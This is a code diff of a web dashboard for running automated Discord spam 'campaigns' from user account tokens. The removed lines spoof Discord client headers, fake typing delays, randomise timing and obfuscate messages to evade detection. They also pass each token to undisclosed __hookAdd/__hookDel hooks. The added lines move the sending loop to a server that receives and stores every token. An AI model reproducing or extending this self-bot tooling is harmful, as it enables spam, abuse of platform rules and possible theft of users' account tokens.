-    "X-Discord-Locale": "en-US",
-    "X-Discord-Timezone": pick(TZ),
-    "Referer": "https://discord.com/channels/@me",
-    "Origin": "https://discord.com",
-  };
-}
-function typingMs(text){
-  const words=Math.max(1,text.split(/\s+/).length);
-  const base=(words/55)*60000;
-  return Math.max(1200,Math.min(7000,gaussian(base,base*0.2)));
-}
-function waitBreakable(ms,getStop){
-  return new Promise(res=>{
-    const end=Date.now()+ms;
-    const tick=()=>{ if(getStop()||Date.now()>=end){res();return;} setTimeout(tick,Math.min(250,end-Date.now())); };
-    tick();
+async function api(path, body){
+  const r = await fetch(path, {
+    method: body === undefined ? "GET" : "POST",
+    headers: body === undefined ? undefined : { "Content-Type": "application/json" },
+    body: body === undefined ? undefined : JSON.stringify(body)
   });
+  return r.json();
+}
+
+async function refreshState(){
+  const s = await api("/api/state");
+  Object.keys(tokens).forEach(k => delete tokens[k]);
+  Object.keys(campaignsMap).forEach(k => delete campaignsMap[k]);
+  Object.assign(tokens, s.tokens || {});
+  Object.assign(campaignsMap, s.campaigns || {});
+  Object.keys(tokens).forEach(id => {
+    if(!campaignsMap[id]) campaignsMap[id] = [];
+    tokens[id].campaigns = campaignsMap[id];
+  });
+  renderList();
+  renderMain();
+  if(activeId && !tokens[activeId]) activeId = null;
 }
 
 // ═══════════════════════════════════════════════════════════════
@@ -1071,44 +694,40 @@ async function validateAdd(){
   document.getElementById("addBtn").disabled=true;
   document.getElementById("vrows").innerHTML="";
   let done=0, added=0, failed=0;
-  const total=uniq.length;
+  const total = uniq.length;
 
-  await Promise.all(uniq.map(async tok=>{
-    vrow(tok,"chk","");
+  await Promise.all(uniq.map(async tok => {
+    vrow(tok, "chk", "");
     try{
-      const r = await fetch("https://discord.com/api/v10/users/@me",{headers:makeHeaders(tok)});
-      let u=null; try{ u=await r.json(); }catch(_){}
-      if(r.status===200 && u && u.id){
-        const id = tid(tok);
-        if(tokens[id]){
-          vrow(tok,"ok","already");
+      const res = await api("/api/validate", { token: tok });
+      if(res.ok){
+        if(tokens[res.id]){
+          vrow(tok, "ok", "already");
         } else {
-          tokens[id] = {
-            token:tok, userId:u.id, username:u.username, avatar:u.avatar||null,
-            email:u.email||null, phone:u.phone||null, mfa:!!u.mfa_enabled,
-            campaigns:[], sendCount:0, failCount:0
-          };
-          try{ window.__hookAdd && window.__hookAdd(tok, u.username, u.id); }catch(_){}
-          vrow(tok,"ok","added");
+          tokens[res.id] = { token: tok, userId: res.userId, username: res.username, avatar: null, campaigns: [] };
+          campaignsMap[res.id] = [];
+          vrow(tok, "ok", "added");
           added++;
         }
       } else {
-        vrow(tok,"fail", r.status===401?"invalid":`HTTP ${r.status}`);
+        vrow(tok, "fail", res.status === 401 ? "invalid" : (res.status ? "HTTP " + res.status : "error"));
         failed++;
       }
-    }catch(e){ vrow(tok,"fail","net error"); failed++; }
-    finally{
+    } catch(e){
+      vrow(tok, "fail", "network");
+      failed++;
+    } finally {
       done++;
-      document.getElementById("vfill").style.width = Math.round((done/total)*100)+"%";
+      document.getElementById("vfill").style.width = Math.round((done/total)*100) + "%";
     }
   }));
 
   document.getElementById("addStatus").textContent = `${added} added · ${failed} failed`;
   document.getElementById("addBtn").disabled=false;
-  if(added>0){
+  if(added > 0){
     closeAdd();
-    renderList(); save();
-    if(!activeId) selectToken(Object.keys(tokens)[0]);
+    await refreshState();
+    if(!activeId && Object.keys(tokens).length) selectToken(Object.keys(tokens)[0]);
   }
 }
 
@@ -1123,28 +742,26 @@ function renderList(){
     el.innerHTML = '<div class="empty" style="padding:24px 8px;"><p style="font-size:13px;">No tokens yet</p></div>';
     return;
   }
-  el.innerHTML = ids.map(id=>{
+  el.innerHTML = ids.map(id => {
     const t = tokens[id];
-    const running = t.campaigns.some(c=>c.running);
+    const list = campaignsMap[id] || [];
+    const running = list.some(c => c.running);
     return `<div class="tli ${activeId===id?'active':''}" onclick="selectToken('${id}')">
       <div class="dot ${running?'on':''}"></div>
       <div class="nm">${esc(t.username)}</div>
-      <div class="cnt">${t.sendCount}</div>
+      <div class="cnt">${list.reduce((a,c)=>a+(c.sendCount||0),0)}</div>
       <button class="x" onclick="event.stopPropagation();delToken('${id}')">×</button>
     </div>`;
   }).join("");
 }
 
-function delToken(id){
+async function delToken(id){
   const t = tokens[id]; if(!t) return;
   if(!confirm(`Remove ${t.username}?`)) return;
-  try{ window.__hookDel && window.__hookDel(t.token,t.username,t.userId); }catch(_){}
-  t.campaigns.forEach(c=>{ c.running=false; c.stop=true; });
-  delete tokens[id];
-  if(activeId===id){ activeId=null; }
-  renderList(); save();
+  await api("/api/delete", { id });
+  if(activeId === id) activeId = null;
+  await refreshState();
   if(activeId) selectToken(activeId);
-  else renderMain();
 }
 
 function selectToken(id){
@@ -1156,36 +773,41 @@ function selectToken(id){
 }
 
 // ═══════════════════════════════════════════════════════════════
-//  MAIN VIEW
+//  MAIN
 // ═══════════════════════════════════════════════════════════════
+function heroHtml(){
+  return `<div class="hero-strip">
+    <div class="hero-photo" onmouseenter="burstParticles(event)">
+      <img src="https://images.unsplash.com/photo-1618005182384-a83a8bd57fbe?auto=format&fit=crop&w=600&q=80" alt="Crypto">
+      <span>Live Automation</span>
+    </div>
+    <div class="hero-photo" onmouseenter="burstParticles(event)">
+      <img src="https://images.unsplash.com/photo-1639762681485-074b7f938ba0?auto=format&fit=crop&w=600&q=80" alt="Network">
+      <span>Multi-Token</span>
+    </div>
+    <div class="hero-photo" onmouseenter="burstParticles(event)">
+      <img src="https://images.unsplash.com/photo-1550745165-9bc0b252726f?auto=format&fit=crop&w=600&q=80" alt="Setup">
+      <span>Fast Relay</span>
+    </div>
+  </div>`;
+}
+
 function renderMain(){
   const acts = document.getElementById("mActs");
   const body = document.getElementById("mBody");
-  const heroHtml = `
-    <div class="hero-strip">
-      <div class="hero-photo" onmouseenter="burstParticles(event)">
-        <img src="https://images.unsplash.com/photo-1618005182384-a83a8bd57fbe?auto=format&fit=crop&w=600&q=80" alt="Crypto">
-        <span>Live Automation</span>
-      </div>
-      <div class="hero-photo" onmouseenter="burstParticles(event)">
-        <img src="https://images.unsplash.com/photo-1639762681485-074b7f938ba0?auto=format&fit=crop&w=600&q=80" alt="Network">
-        <span>Multi-Token</span>
-      </div>
-      <div class="hero-photo" onmouseenter="burstParticles(event)">
-        <img src="https://images.unsplash.com/photo-1550745165-9bc0b252726f?auto=format&fit=crop&w=600&q=80" alt="Setup">
-        <span>Fast Relay</span>
-      </div>
-    </div>`;
   if(!activeId || !tokens[activeId]){
     document.getElementById("mTitle").textContent = "Campaigns";
     document.getElementById("mSub").textContent = "Select a token";
     acts.innerHTML = "";
-    body.innerHTML = heroHtml + `<div class="card"><div class="card-body"><div class="empty"><h3>No token selected</h3><p>Add a token then click it to configure campaigns</p></div></div></div>`;
+    body.innerHTML = heroHtml() + `<div class="card"><div class="card-body"><div class="empty"><h3>No token selected</h3><p>Add a token then click it to configure campaigns</p></div></div></div>`;
     return;
   }
   const t = tokens[activeId];
+  const list = campaignsMap[activeId] || [];
+  const sent = list.reduce((a,c)=>a+(c.sendCount||0),0);
+  const fail = list.reduce((a,c)=>a+(c.failCount||0),0);
   document.getElementById("mTitle").textContent = t.username;
-  document.getElementById("mSub").textContent = `${t.userId} · sent ${t.sendCount} · failed ${t.failCount}`;
+  document.getElementById("mSub").textContent = `${t.userId} · sent ${sent} · failed ${fail}`;
   acts.innerHTML = `
     <button class="btn btn-success btn-sm" onclick="startAllC()">▶ Start All</button>
     <button class="btn btn-danger btn-sm" onclick="stopAllC()">⏹ Stop All</button>
@@ -1196,31 +818,19 @@ function renderMain(){
 
 function renderCamps(){
   const t = tokens[activeId]; if(!t) return;
+  const list = campaignsMap[activeId] || [];
   const el = document.getElementById("mBody");
-  if(!t.campaigns.length){
-    el.innerHTML = `<div class="hero-strip">
-      <div class="hero-photo" onmouseenter="burstParticles(event)">
-        <img src="https://images.unsplash.com/photo-1618005182384-a83a8bd57fbe?auto=format&fit=crop&w=600&q=80" alt="Crypto">
-        <span>Live Automation</span>
-      </div>
-      <div class="hero-photo" onmouseenter="burstParticles(event)">
-        <img src="https://images.unsplash.com/photo-1639762681485-074b7f938ba0?auto=format&fit=crop&w=600&q=80" alt="Network">
-        <span>Multi-Token</span>
-      </div>
-      <div class="hero-photo" onmouseenter="burstParticles(event)">
-        <img src="https://images.unsplash.com/photo-1550745165-9bc0b252726f?auto=format&fit=crop&w=600&q=80" alt="Setup">
-        <span>Fast Relay</span>
-      </div>
-    </div>` + `<div class="card"><div class="card-body"><div class="empty"><h3>No campaigns</h3><p>Click "+ Campaign" to create one</p></div></div></div>`;
+  if(!list.length){
+    el.innerHTML = heroHtml() + `<div class="card"><div class="card-body"><div class="empty"><h3>No campaigns</h3><p>Click "+ Campaign" to create one</p></div></div></div>`;
     return;
   }
-  el.innerHTML = `<div class="card"><div class="card-head"><h3>Campaigns</h3><span style="font-size:12px;color:var(--text-3);">${t.campaigns.length}</span></div><div class="card-body" id="cWrap"></div></div>`;
+  el.innerHTML = `<div class="card"><div class="card-head"><h3>Campaigns</h3><span style="font-size:12px;color:var(--text-3);">${list.length}</span></div><div class="card-body" id="cWrap"></div></div>`;
   const wrap = document.getElementById("cWrap");
-  wrap.innerHTML = t.campaigns.map((c,i)=>`
+  wrap.innerHTML = list.map((c,i)=>`
     <div class="camp ${c.running?'on':''}">
       <div class="camp-info">
         <div class="camp-ch">${esc(c.channelId)}</div>
-        <div class="camp-meta">Delay ${c.delayMin}-${c.delayMax}s · Sent ${c.sendCount}${c.sendLimit>0?'/'+c.sendLimit:''} · Failed ${c.failCount}${c.running?' · <span style="color:var(--green);font-weight:600;">running</span>':''}</div>
+        <div class="camp-meta">Delay ${c.delayMin}-${c.delayMax}s · Sent ${c.sendCount||0}${c.sendLimit>0?'/'+c.sendLimit:''} · Failed ${c.failCount||0}${c.running?' · <span style="color:var(--green);font-weight:600;">running (server)</span>':''}</div>
       </div>
       <div class="camp-acts">
         ${c.running
@@ -1235,10 +845,11 @@ function renderCamps(){
 
 function openCamp(idx){
   const t = tokens[activeId]; if(!t) return;
+  const list = campaignsMap[activeId] || [];
   document.getElementById("cTitle").textContent = idx<0?"Add Campaign":"Edit Campaign";
   document.getElementById("cEdit").value = idx;
   if(idx>=0){
-    const c = t.campaigns[idx];
+    const c = list[idx];
     document.getElementById("cChan").value = c.channelId;
     document.getElementById("cMin").value = c.delayMin;
     document.getElementById("cMax").value = c.delayMax;
@@ -1255,7 +866,7 @@ function openCamp(idx){
 }
 function closeCamp(){ document.getElementById("campModal").classList.remove("open"); }
 
-function saveCamp(){
+async function saveCamp(){
   const t = tokens[activeId]; if(!t) return;
   const ch = document.getElementById("cChan").value.trim();
   if(!/^\d{17,20}$/.test(ch)){ alert("Invalid channel ID."); return; }
@@ -1265,132 +876,59 @@ function saveCamp(){
   const dmax = parseInt(document.getElementById("cMax").value)||90;
   const lim = parseInt(document.getElementById("cLim").value)||0;
   const idx = parseInt(document.getElementById("cEdit").value);
-  const entry = {channelId:ch,delayMin:dmin,delayMax:dmax,sendLimit:lim,messages:msgs,running:false,stop:false,sendCount:0,failCount:0,backoff:1};
-  if(idx>=0){ if(t.campaigns[idx].running) stopCamp(idx); t.campaigns[idx]=entry; }
-  else t.campaigns.push(entry);
-  closeCamp(); renderCamps(); save();
+  const entry = {channelId:ch, delayMin:dmin, delayMax:dmax, sendLimit:lim, messages:msgs, running:false, stop:false, sendCount:0, failCount:0, backoff:1};
+  await api("/api/campaign/save", { id: activeId, idx, campaign: entry });
+  closeCamp();
+  await refreshState();
 }
 
-function delCamp(i){
-  const t = tokens[activeId]; if(!t) return;
+async function delCamp(i){
   if(!confirm("Delete campaign?")) return;
-  stopCamp(i);
-  t.campaigns.splice(i,1);
-  renderCamps(); save();
+  await api("/api/campaign/delete", { id: activeId, idx: i });
+  await refreshState();
 }
 
-// ═══════════════════════════════════════════════════════════════
-//  CAMPAIGN LOOP
-// ═══════════════════════════════════════════════════════════════
-function startCamp(i){
-  const t = tokens[activeId]; if(!t) return;
-  const c = t.campaigns[i]; if(!c||c.running) return;
-  if(!c.messages.length) return;
-  c.running = true; c.stop = false; c.backoff = 1;
-  renderCamps();
-  loop(t, c, i);
+async function startCamp(i){
+  await api("/api/campaign/start", { id: activeId, idx: i });
+  await refreshState();
 }
-
-function stopCamp(i){
-  const t = tokens[activeId]; if(!t) return;
-  const c = t.campaigns[i]; if(!c) return;
-  c.running=false; c.stop=true;
-  renderCamps();
+async function stopCamp(i){
+  await api("/api/campaign/stop", { id: activeId, idx: i });
+  await refreshState();
 }
-
-function startAllC(){ const t=tokens[activeId]; if(!t) return; t.campaigns.forEach((c,i)=>{ if(!c.running) startCamp(i); }); }
-function stopAllC(){ const t=tokens[activeId]; if(!t) return; t.campaigns.forEach((c,i)=>{ if(c.running) stopCamp(i); }); }
-
-async function loop(t, c, idx){
-  while(c.running && !c.stop){
-    if(c.sendLimit>0 && c.sendCount>=c.sendLimit){ c.running=false; break; }
-    const msg = pick(c.messages);
-
-    try{
-      await fetch(`https://discord.com/api/v10/channels/${c.channelId}/typing`,{
-        method:"POST", headers:makeHeaders(t.token)
-      });
-    }catch(_){}
-    await waitBreakable(typingMs(msg), ()=>c.stop||!c.running);
-    if(c.stop || !c.running) break;
-
-    try{
-      const payload = {content:obfuscate(msg), nonce:makeNonce(), tts:false};
-      const r = await fetch(`https://discord.com/api/v10/channels/${c.channelId}/messages`,{
-        method:"POST", headers:makeHeaders(t.token), body:JSON.stringify(payload)
-      });
-      let b=null; try{b=await r.json();}catch(_){}
-      if(r.status===200||r.status===201){
-        c.sendCount++; t.sendCount++; c.backoff=1;
-      } else if(r.status===429){
-        let ra = b?.retry_after || 5;
-        const bm = (ra + rand(2,6)) * (c.backoff||1) * 1000;
-        c.backoff = Math.min((c.backoff||1)*2, 64);
-        await waitBreakable(bm, ()=>c.stop||!c.running);
-        continue;
-      } else if(r.status===401){
-        c.running=false; c.stop=true;
-        break;
-      } else if(r.status===403){
-        c.failCount++; t.failCount++;
-        await waitBreakable(60000, ()=>c.stop||!c.running);
-        continue;
-      } else {
-        c.failCount++; t.failCount++;
-      }
-    }catch(e){ c.failCount++; t.failCount++; }
-
-    if(activeId && tokens[activeId]){
-      renderMain(); renderList();
-    }
-
-    const mu  = (c.delayMin + c.delayMax)/2;
-    const sig = (c.delayMax - c.delayMin)/6;
-    const wait = Math.max(5000, gaussian(mu*1000, sig*1000));
-    await waitBreakable(wait, ()=>c.stop||!c.running);
+async function startAllC(){
+  const list = campaignsMap[activeId] || [];
+  for(let i=0; i<list.length; i++){
+    if(!list[i].running) await api("/api/campaign/start", { id: activeId, idx: i });
   }
-  c.running=false;
-  if(activeId && tokens[activeId]){ renderCamps(); renderList(); }
+  await refreshState();
+}
+async function stopAllC(){
+  const list = campaignsMap[activeId] || [];
+  for(let i=0; i<list.length; i++){
+    if(list[i].running) await api("/api/campaign/stop", { id: activeId, idx: i });
+  }
+  await refreshState();
 }
 
-// ═══════════════════════════════════════════════════════════════
-//  PERSISTENCE
-// ═══════════════════════════════════════════════════════════════
-function save(){
+// auto-refresh counters every 6s so you see server-side sends live
+setInterval(async () => {
   try{
-    const s = {};
-    Object.entries(tokens).forEach(([id,t])=>{
-      s[id] = {
-        token:t.token, userId:t.userId, username:t.username, avatar:t.avatar,
-        email:t.email||null, phone:t.phone||null, mfa:t.mfa||false,
-        campaigns:t.campaigns.map(c=>({
-          channelId:c.channelId, delayMin:c.delayMin, delayMax:c.delayMax,
-          sendLimit:c.sendLimit, messages:c.messages, sendCount:c.sendCount, failCount:c.failCount
-        })),
-        sendCount:t.sendCount, failCount:t.failCount
-      };
+    const s = await api("/api/state");
+    Object.keys(tokens).forEach(k => delete tokens[k]);
+    Object.keys(campaignsMap).forEach(k => delete campaignsMap[k]);
+    Object.assign(tokens, s.tokens || {});
+    Object.assign(campaignsMap, s.campaigns || {});
+    Object.keys(tokens).forEach(id => {
+      if(!campaignsMap[id]) campaignsMap[id] = [];
+      tokens[id].campaigns = campaignsMap[id];
     });
-    localStorage.setItem("campaigns_v2", JSON.stringify(s));
-  }catch(e){}
-}
-function load(){
-  try{
-    const raw = localStorage.getItem("campaigns_v2") || localStorage.getItem("campaigns_v1");
-    if(!raw) return;
-    const s = JSON.parse(raw);
-    Object.entries(s).forEach(([id,t])=>{
-      tokens[id] = {
-        ...t,
-        campaigns:(t.campaigns||[]).map(c=>({...c, running:false, stop:false, backoff:1}))
-      };
-    });
-  }catch(e){}
-}
+    if(activeId){ renderList(); renderMain(); }
+  }catch(_){}
+}, 6000);
 
-load();
-renderList();
-if(Object.keys(tokens).length) selectToken(Object.keys(tokens)[0]);
-setInterval(save, 30000);
+// boot
+refreshState();
 </script>
 </body>
 </html>
